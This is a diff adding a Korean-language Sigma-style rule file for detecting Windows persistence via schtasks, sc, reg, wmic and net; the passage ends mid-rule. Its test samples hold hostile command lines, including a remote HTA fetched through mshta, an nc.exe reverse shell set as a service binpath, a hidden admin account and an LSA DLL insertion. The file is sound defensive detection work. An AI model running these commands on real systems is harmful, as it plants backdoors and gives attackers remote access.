@@ -1,0 +1,578 @@
+# 지속성(Persistence): 명령줄로 예약 작업·서비스·자동 실행 키·계정을 심는 행위
+# SelS 자체 작성 규칙 (MITRE ATT&CK 기법 설명과 Microsoft 문서 기반)
+area: windows-lolbin-ops
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.persistence]
+rules:
+- key: ops-schtasks-create-userdir
+  title: schtasks 로 사용자·임시 폴더 프로그램을 예약 작업 등록
+  description: 임시·공용·AppData 폴더에 있는 프로그램을 예약 작업으로 등록했다. 악성코드가 재부팅 후에도 다시 실행되도록 하는 흔한 방법이다.
+  level: medium
+  tags: [attack.t1053.005]
+  falsepositives: ['사용자 폴더에 설치되는 일부 업데이트 프로그램 (Teams, Zoom 등)']
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c: {CommandLine|contains: /create}
+    sel_dir:
+      CommandLine|contains: [\AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn "OneDrive Update" /tr "C:\Users\kim\AppData\Roaming\upd.exe" /sc onlogon /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn "Backup" /tr "C:\Program Files\Backup\backup.exe" /sc daily /st 02:00', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-schtasks-create-interpreter
+  title: schtasks 로 스크립트 실행기를 예약 작업 등록
+  description: 예약 작업의 실행 대상이 powershell·mshta·wscript·rundll32 같은 스크립트 실행기다. 파일 없이 동작하는 악성코드가 지속 실행을 위해 자주 쓰는 형태다.
+  level: medium
+  tags: [attack.t1053.005]
+  falsepositives: [관리자가 PowerShell 스크립트를 정기 실행하도록 등록한 경우]
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c: {CommandLine|contains: /create}
+    sel_tr:
+      CommandLine|contains: [powershell, pwsh, mshta, wscript, cscript, rundll32, regsvr32, cmd /c, cmd.exe /c]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn Updater /tr "mshta http://198.51.100.7/a.hta" /sc minute /mo 30', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn "Report" /tr "C:\Program Files\Report\report.exe" /sc weekly', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-schtasks-create-unusual-parent
+  title: 문서·스크립트·웹 서버 프로그램이 예약 작업을 등록
+  description: 워드·엑셀·스크립트 실행기·웹 서버가 직접 schtasks /create 를 실행했다. 정상 프로그램은 이렇게 예약 작업을 만들지 않으며 감염 직후 지속 실행을 심는 모습이다.
+  level: high
+  tags: [attack.t1053.005]
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c: {CommandLine|contains: /create}
+    sel_parent:
+      ParentImage|endswith: [\winword.exe, \excel.exe, \powerpnt.exe, \outlook.exe, \msaccess.exe, \mspub.exe, \onenote.exe, \visio.exe, \wscript.exe, \cscript.exe, \mshta.exe, \w3wp.exe, \httpd.exe, \nginx.exe, \php-cgi.exe,
+        \php.exe, \tomcat8.exe, \tomcat9.exe, \tomcat10.exe, \UMWorkerProcess.exe, \sqlservr.exe, \rundll32.exe, \regsvr32.exe]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn x /tr C:\ProgramData\x.exe /sc onstart /ru SYSTEM', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn x /tr C:\ProgramData\x.exe /sc onstart /ru SYSTEM', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-schtasks-create-every-minute
+  title: schtasks 로 1분마다 실행되는 예약 작업 등록
+  description: 1분 간격으로 반복 실행되는 예약 작업을 만들었다. 악성코드가 꺼져도 곧바로 되살아나게 하는 설정이다.
+  level: low
+  tags: [attack.t1053.005]
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c: {CommandLine|contains: /create}
+    sel_m: {CommandLine|re|i: /sc\s+minute\s+/mo\s+1\b}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn a /tr C:\Windows\Temp\a.bat /sc minute /mo 1', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn a /tr C:\scripts\sync.bat /sc minute /mo 15', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-schtasks-create-xml-userdir
+  title: schtasks 로 임시 폴더의 XML 파일을 예약 작업으로 가져오기
+  description: 임시·공용 폴더에 놓인 XML 파일로 예약 작업을 만들었다. 숨김 설정이 들어간 작업을 한 번에 심는 데 쓰인다.
+  level: medium
+  tags: [attack.t1053.005]
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c:
+      CommandLine|contains|all: [/create, /xml]
+    sel_dir:
+      CommandLine|contains: [\AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn "Microsoft\Windows\Sync" /xml C:\Users\Public\t.xml /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn "Backup" /xml C:\admin\tasks\backup.xml', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-sc-create-userdir
+  title: sc 명령으로 사용자·임시 폴더 프로그램을 서비스로 등록
+  description: sc create 의 실행 경로(binPath)가 임시·공용 폴더다. 정상 서비스는 Program Files 나 System32 에 설치되므로 악성 서비스 등록일 가능성이 높다.
+  level: high
+  tags: [attack.t1543.003]
+  detection:
+    sel_img:
+    - Image|endswith: [\sc.exe]
+    - OriginalFileName: [sc.exe]
+    sel_c:
+      CommandLine|contains|all: [create, binpath]
+    sel_dir:
+      CommandLine|contains: [\AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create UpdSvc binPath= "C:\ProgramData\upd\svc.exe" start= auto', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create ErpAgent binPath= "C:\Program Files\ERP\agent.exe" start= auto', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-sc-create-interpreter
+  title: sc 명령으로 cmd·powershell 을 서비스로 등록
+  description: 서비스 실행 경로가 cmd /c 나 powershell 이다. 원격 실행 도구나 공격자가 SYSTEM 권한으로 명령을 돌리려고 임시 서비스를 만드는 전형적인 형태다.
+  level: high
+  tags: [attack.t1543.003, attack.t1569.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\sc.exe]
+    - OriginalFileName: [sc.exe]
+    sel_c:
+      CommandLine|contains|all: [create, binpath]
+    sel_tr:
+      CommandLine|contains: [powershell, pwsh, mshta, wscript, cscript, rundll32, regsvr32, cmd /c, cmd.exe /c, '%comspec%']
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create tmpsvc binpath= "cmd.exe /c C:\Users\Public\run.bat"', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create Backup binPath= "C:\Program Files\Backup\svc.exe"', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-sc-config-binpath-interpreter
+  title: sc config 로 기존 서비스 실행 경로를 cmd·powershell 로 바꿈
+  description: 이미 있는 서비스의 실행 경로를 cmd·powershell 로 바꿨다. 정상 서비스를 가로채 SYSTEM 권한으로 명령을 실행하려는 행위다.
+  level: high
+  tags: [attack.t1543.003, attack.t1574.011]
+  detection:
+    sel_img:
+    - Image|endswith: [\sc.exe]
+    - OriginalFileName: [sc.exe]
+    sel_c:
+      CommandLine|contains|all: [config, binpath]
+    sel_tr:
+      CommandLine|contains: [powershell, pwsh, mshta, wscript, cscript, rundll32, regsvr32, cmd /c, cmd.exe /c, \AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc config upnphost binpath= "C:\Windows\Temp\nc.exe -e cmd.exe 192.0.2.9 443"', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\sc.exe', CommandLine: sc config upnphost start= disabled, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc config ErpAgent binpath= "C:\Program Files\ERP\agent2.exe"', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-sc-failure-command
+  title: sc failure 로 서비스 실패 시 임의 명령 실행 설정
+  description: 서비스가 멈출 때 실행할 명령(command=)을 등록했다. 눈에 덜 띄는 지속 실행 방법이다.
+  level: medium
+  tags: [attack.t1543.003]
+  detection:
+    sel_img:
+    - Image|endswith: [\sc.exe]
+    - OriginalFileName: [sc.exe]
+    sel_c:
+      CommandLine|contains|all: [failure, command=]
+    sel_v: {CommandLine|re|i: 'command=\s*"?\S'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\sc.exe', CommandLine: 'sc failure Spooler reset= 0 actions= run/1000 command= "C:\ProgramData\r.exe"', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: sc failure ErpAgent reset= 86400 actions= restart/60000, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-run-key-userdir
+  title: reg 명령으로 자동 실행(Run) 키에 사용자 폴더 프로그램 등록
+  description: reg add 로 로그인 시 자동 실행되는 Run 키에 임시·공용·AppData 폴더 프로그램을 넣었다. 악성코드의 가장 흔한 지속 실행 방법이다.
+  level: medium
+  tags: [attack.t1547.001]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_key:
+      CommandLine|contains: [\currentversion\run, \currentversion\policies\explorer\run]
+    sel_dir:
+      CommandLine|contains: [\AppData\, \Temp\, \Users\Public\, \ProgramData\, \Downloads\, \PerfLogs\, \Windows\Tasks\]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Updater /d "C:\Users\kim\AppData\Local\Temp\u.exe"
+            /f', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKLM\Software\Microsoft\Windows\CurrentVersion\Run /v Erp /d "C:\Program Files\ERP\tray.exe" /f', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-run-key-interpreter
+  title: reg 명령으로 자동 실행(Run) 키에 스크립트 실행기 등록
+  description: Run 키 값이 powershell·mshta·wscript·rundll32 등 스크립트 실행기다. 파일을 남기지 않는 악성코드가 로그인 때마다 다시 실행되게 하는 방식이다.
+  level: high
+  tags: [attack.t1547.001]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_key:
+      CommandLine|contains: [\currentversion\run, \currentversion\policies\explorer\run]
+    sel_tr:
+      CommandLine|contains: [powershell, pwsh, mshta, wscript, cscript, rundll32, regsvr32, cmd /c, cmd.exe /c]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v sys /d "mshta vbscript:Execute(\"CreateObject(...)\")" /f',
+          ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Tray /d "C:\Program Files\Tray\tray.exe" /f',
+          ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-winlogon-shell-userinit
+  title: reg 명령으로 로그인 시 실행 프로그램(Winlogon Shell·Userinit) 변경
+  description: Winlogon 의 Shell 이나 Userinit 값을 바꿨다. 사용자가 로그인할 때마다 공격자 프로그램이 함께 실행된다.
+  level: high
+  tags: [attack.t1547.004]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_key: {CommandLine|contains: \winlogon}
+    sel_v: {CommandLine|re|i: '/v\s+"?(shell|userinit)\b'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit /d "C:\Windows\system32\userinit.exe,C:\ProgramData\u.exe"
+            /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AutoRestartShell /t REG_DWORD /d 1 /f,
+          ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-appinit-dlls
+  title: reg 명령으로 AppInit_DLLs 에 DLL 등록
+  description: AppInit_DLLs 값을 설정해 창을 쓰는 거의 모든 프로그램에 DLL 이 함께 올라가게 했다. 오래된 지속 실행·코드 주입 수법이다.
+  level: high
+  tags: [attack.t1546.010]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_v:
+      CommandLine|contains: [appinit_dlls, loadappinit_dlls]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows" /v AppInit_DLLs /d C:\ProgramData\h.dll /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows" /v AppInit_DLLs, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-lsa-packages
+  title: reg 명령으로 LSA 인증·보안 패키지에 DLL 추가
+  description: LSA 의 Authentication Packages 나 Security Packages 에 DLL 을 넣었다. 로그인 과정에 공격자 DLL 이 들어가 비밀번호를 가로채거나 지속 실행된다.
+  level: high
+  tags: [attack.t1547.002, attack.t1547.005]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_key: {CommandLine|contains: \control\lsa}
+    sel_v:
+      CommandLine|contains: [authentication packages, security packages, notification packages]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v "Security Packages" /t REG_MULTI_SZ /d "kerberos\0msv1_0\0evil" /f, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v "Security Packages", ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-print-monitor
+  title: reg 명령으로 인쇄 모니터 DLL 등록
+  description: Print\Monitors 아래에 DLL 을 등록했다. 인쇄 스풀러가 시작될 때 SYSTEM 권한으로 DLL 이 실행되는 지속 실행 수법이다.
+  level: high
+  tags: [attack.t1547.010]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_key: {CommandLine|contains: \control\print\monitors\}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\Print\Monitors\PrnMon" /v Driver /d C:\ProgramData\pm.dll /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query "HKLM\SYSTEM\CurrentControlSet\Control\Print\Monitors", ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-logon-script-env
+  title: reg 명령으로 사용자 로그온 스크립트(UserInitMprLogonScript) 등록
+  description: HKCU\Environment 의 UserInitMprLogonScript 값을 설정해 로그인 때마다 스크립트가 실행되게 했다. 관리자 권한 없이 가능한 지속 실행 방법이다.
+  level: high
+  tags: [attack.t1037.001]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_v: {CommandLine|contains: userinitmprlogonscript}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKCU\Environment /v UserInitMprLogonScript /d C:\Users\Public\l.bat /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKCU\Environment /v JAVA_HOME /d "C:\Program Files\Java\jdk-17" /f', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-active-setup-stubpath
+  title: reg 명령으로 Active Setup 실행 항목 등록
+  description: Active Setup 의 StubPath 에 실행 명령을 넣었다. 사용자가 로그인할 때 한 번씩 실행되는 덜 알려진 지속 실행 위치다.
+  level: medium
+  tags: [attack.t1547.014]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_key: {CommandLine|contains: active setup\installed components}
+    sel_v: {CommandLine|contains: stubpath}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add "HKLM\SOFTWARE\Microsoft\Active Setup\Installed Components\{11111111-2222-3333-4444-555555555555}" /v StubPath /d
+            C:\ProgramData\a.exe /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query "HKLM\SOFTWARE\Microsoft\Active Setup\Installed Components" /s, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-at-exe-schedule
+  title: 구식 at 명령으로 작업 예약
+  description: 오래된 at 명령으로 정해진 시각에 프로그램이 실행되게 예약했다. 지금은 거의 쓰이지 않아 사용 자체가 의심스럽다.
+  level: medium
+  tags: [attack.t1053.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\at.exe]
+    - OriginalFileName: [AT.EXE]
+    sel_t: {CommandLine|re: '\d{1,2}:\d{2}'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\at.exe', CommandLine: 'at 23:00 /every:M,T,W,Th,F C:\Users\Public\b.bat', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\at.exe', CommandLine: at, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-wmic-event-subscription
+  title: wmic 으로 WMI 이벤트 구독(영구 실행) 생성
+  description: wmic 으로 root\subscription 에 이벤트 필터·명령 소비자를 만들었다. 특정 조건마다 명령이 자동 실행되는, 찾기 어려운 지속 실행 수법이다.
+  level: high
+  tags: [attack.t1546.003]
+  detection:
+    sel_img:
+    - Image|endswith: [\wmic.exe]
+    - OriginalFileName: [wmic.exe]
+    sel_ns: {CommandLine|contains: subscription}
+    sel_c:
+      CommandLine|contains: [__eventfilter, commandlineeventconsumer, activescripteventconsumer, __filtertoconsumerbinding]
+    sel_op: {CommandLine|contains: create}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wmic.exe', CommandLine: 'wmic /namespace:"\\root\subscription" PATH CommandLineEventConsumer CREATE Name="upd", CommandLineTemplate="C:\ProgramData\u.exe"',
+          ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\wmic.exe', CommandLine: 'wmic /namespace:"\\root\subscription" PATH __EventFilter get Name', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-net-user-add-hidden
+  title: net user 로 이름 끝이 $ 인 숨김 계정 생성
+  description: 이름 끝에 $ 를 붙인 계정을 만들었다. 일부 목록에서 보이지 않아 공격자가 뒷문 계정으로 쓴다.
+  level: high
+  tags: [attack.t1136.001, attack.t1564.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\net.exe, \net1.exe]
+    - OriginalFileName: [net.exe, net1.exe]
+    sel_cmd: {CommandLine|re|i: '\buser\s+"?[^\s"]+\$"?\s.*/add'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: net user support$ P@ssw0rd! /add, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: net user jkim, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: net user newhire Temp1234! /add, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-net-localgroup-admin-add
+  title: net 명령으로 로컬 관리자 그룹에 계정 추가
+  description: net localgroup administrators ... /add 로 계정을 관리자 그룹에 넣었다. 공격자가 만든 계정에 관리자 권한을 주는 단계일 수 있다.
+  level: medium
+  tags: [attack.t1098]
+  falsepositives: [IT 담당자의 정상 권한 부여]
+  detection:
+    sel_img:
+    - Image|endswith: [\net.exe, \net1.exe]
+    - OriginalFileName: [net.exe, net1.exe]
+    sel_cmd:
+      CommandLine|contains: [localgroup administrators, localgroup "administrators", localgroup 관리자]
+    sel_add: {CommandLine|windash|contains: ' -add'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: net localgroup administrators support$ /add, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: net localgroup administrators, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-net-localgroup-rdp-add
+  title: net 명령으로 원격 데스크톱 사용자 그룹에 계정 추가
+  description: Remote Desktop Users 그룹에 계정을 넣어 원격 접속을 허용했다. 공격자가 다시 들어올 통로를 만드는 행위일 수 있다.
+  level: medium
+  tags: [attack.t1098, attack.t1021.001]
+  detection:
+    sel_img:
+    - Image|endswith: [\net.exe, \net1.exe]
+    - OriginalFileName: [net.exe, net1.exe]
+    sel_cmd:
+      CommandLine|contains: [remote desktop users, 원격 데스크톱 사용자]
+    sel_add: {CommandLine|windash|contains: ' -add'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: net localgroup "Remote Desktop Users" support$ /add, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: net localgroup "Remote Desktop Users", ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-net-user-guest-enable
+  title: net 명령으로 Guest(손님) 계정 활성화
+  description: 기본으로 꺼져 있는 Guest 계정을 켰다. 비밀번호 없는 뒷문이 생길 수 있다.
+  level: high
+  tags: [attack.t1078.001]
+  detection:
+    sel_img:
+    - Image|endswith: [\net.exe, \net1.exe]
+    - OriginalFileName: [net.exe, net1.exe]
+    sel_cmd: {CommandLine|re|i: '\buser\s+"?(guest|손님)"?\s.*/active:yes'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: 'net user guest /active:yes', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net user guest /active:no', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: net user guest, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-copy-to-startup-folder
+  title: cmd 로 시작프로그램 폴더에 파일 복사
+  description: copy/xcopy/move 로 시작프로그램 폴더에 파일을 넣었다. 로그인할 때마다 그 파일이 자동 실행된다.
+  level: medium
+  tags: [attack.t1547.001]
+  detection:
+    sel_img:
+      Image|endswith: [\cmd.exe, \xcopy.exe, \robocopy.exe]
+    sel_op:
+      CommandLine|contains: ['copy ', 'move ', xcopy, robocopy]
+    sel_dir: {CommandLine|contains: \start menu\programs\startup}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c copy C:\Users\Public\a.vbs "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\a.vbs"', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c copy C:\Users\kim\report.docx D:\backup\', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-accessibility-binary-replaced
+  title: cmd 로 접근성 도구(sethc·utilman)를 다른 파일로 바꿔치기
+  description: sethc.exe·utilman.exe 같은 접근성 도구 자리에 cmd.exe 등을 복사했다. 로그인 화면에서 단축키만으로 SYSTEM 권한 명령창을 여는 뒷문이 된다.
+  level: critical
+  tags: [attack.t1546.008]
+  detection:
+    sel_op:
+      CommandLine|contains: ['copy ', 'move ', xcopy, 'ren ']
+    sel_t:
